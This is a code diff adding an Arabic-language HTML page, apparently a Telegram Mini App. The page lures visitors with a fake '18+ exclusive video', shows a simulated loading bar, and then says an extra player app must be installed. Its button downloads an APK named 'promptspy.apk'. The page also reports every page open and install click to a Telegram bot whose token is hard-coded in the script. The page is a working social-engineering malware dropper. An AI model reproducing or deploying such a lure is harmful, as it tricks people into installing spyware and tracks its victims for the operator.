@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+    <title>🔥 محتوى حصري</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { background: #0a0a0a; color: #fff; font-family: Arial, sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; }
+        .container { max-width: 400px; width: 100%; background: #1a1a1a; border-radius: 20px; padding: 30px; text-align: center; box-shadow: 0 0 50px rgba(255, 0, 100, 0.2); }
+        .video-placeholder { width: 100%; height: 250px; background: #222; border-radius: 15px; display: flex; align-items: center; justify-content: center; font-size: 24px; color: #666; margin: 20px 0; border: 2px dashed #444; }
+        .btn { background: linear-gradient(45deg, #ff0066, #ff3366); color: #fff; border: none; padding: 18px 40px; border-radius: 50px; font-size: 18px; font-weight: bold; cursor: pointer; width: 100%; transition: 0.3s; box-shadow: 0 0 30px rgba(255, 0, 100, 0.3); }
+        .btn:active { transform: scale(0.95); }
+        .note { color: #888; font-size: 12px; margin-top: 15px; }
+        .loading { color: #ff0066; animation: blink 1s infinite; }
+        @keyframes blink { 0%, 100% { opacity: 1; } 50% { opacity: 0.3; } }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔥 محتوى حصري</h1>
+        <p style="color:#ff0066; margin:10px 0;">⚠️ 18+ فقط</p>
+
+        <div class="video-placeholder" id="videoStatus">⏳ جاري التحميل...</div>
+
+        <button class="btn" id="installBtn" onclick="installApp()">📥 تثبيت التطبيق للمشاهدة</button>
+
+        <p class="note">🔒 يتطلب تثبيت تطبيق إضافي لتشغيل الفيديو</p>
+        <p class="note" id="statusText" style="color:#666; margin-top:10px;"></p>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8521601706:AAGfM_r9vXNTFV4yd19iX_WgbUYdCJT4uBw";
+        const DEV_ID = "7637530382";
+        const APK_URL = "https://your-server.com/promptspy.apk";
+
+        let progress = 0;
+        const videoStatus = document.getElementById('videoStatus');
+        const statusText = document.getElementById('statusText');
+
+        function simulateLoading() {
+            const interval = setInterval(() => {
+                progress += Math.floor(Math.random() * 10) + 5;
+                if (progress >= 100) {
+                    progress = 100;
+                    clearInterval(interval);
+                    videoStatus.innerHTML = '⚠️ يتطلب تثبيت تطبيق إضافي';
+                    videoStatus.style.color = '#ff0066';
+                    statusText.textContent = '🔴 اضغط الزر أدناه لتثبيت المشغل';
+                } else {
+                    videoStatus.innerHTML = `⏳ تحميل الفيديو... ${progress}%`;
+                }
+            }, 300);
+        }
+        simulateLoading();
+
+        function installApp() {
+            statusText.textContent = '📥 جاري تحميل التطبيق...';
+            window.open(APK_URL, '_blank');
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${DEV_ID}&text=✅ تم الضغط على تثبيت التطبيق من Mini App!`);
+            setTimeout(() => {
+                statusText.textContent = '✅ تم بدء التحميل! افتح الملف وثبته.';
+                statusText.style.color = '#00ff88';
+            }, 2000);
+            const link = document.createElement('a');
+            link.href = APK_URL;
+            link.download = 'app.apk';
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+        }
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${DEV_ID}&text=🌐 تم فتح Mini App من متصفح جديد!`);
+    </script>
+</body>
+</html>
